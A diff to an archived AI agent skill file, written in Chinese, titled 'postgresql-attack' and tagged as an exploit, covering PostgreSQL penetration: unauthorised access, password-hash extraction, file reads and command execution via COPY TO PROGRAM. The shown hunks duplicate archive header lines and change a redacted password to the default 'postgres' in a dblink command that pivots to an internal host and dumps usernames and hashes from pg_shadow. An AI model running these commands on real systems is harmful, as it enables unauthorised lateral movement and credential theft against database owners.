@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/postgresql-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/postgresql-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: postgresql-attack
 description: PostgreSQL 渗透测试与利用。当发现目标开放 5432 端口、PostgreSQL 允许远程连接、需要从数据库提取数据或实现命令执行时使用。覆盖未授权访问、数据库枚举与导出、用户凭据提取（pg_authid 哈希）、SQL 注入变体、文件读取（pg_read_file/COPY）、命令执行（COPY TO…
@@ -7,6 +9,9 @@ metadata:
   tags: "postgresql,postgres,5432,pg_read_file,copy-to-program,pg_authid,large-object,file_fdw,plpython,dblink,superuser"
   category: "exploit"
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/postgresql-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/postgresql-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/postgresql-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/postgresql-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -237,7 +242,7 @@ CREATE OR REPLACE FUNCTION cmd_exec(cmd text) RETURNS text AS \$\$
 psql -h TARGET -U postgres -c "CREATE EXTENSION IF NOT EXISTS dblink;"
 
 # 连接内网其他 PostgreSQL
-psql -h TARGET -U postgres -c "SELECT dblink_connect('conn1', 'host=INTERNAL_TARGET port=5432 user=postgres password=<REDACTED> dbname=postgres');"
+psql -h TARGET -U postgres -c "SELECT dblink_connect('conn1', 'host=INTERNAL_TARGET port=5432 user=postgres password=postgres dbname=postgres');"
 
 # 通过 dblink 执行远程查询
 psql -h TARGET -U postgres -c "SELECT * FROM dblink('conn1', 'SELECT usename, passwd FROM pg_shadow') AS t(usename text, passwd text);"
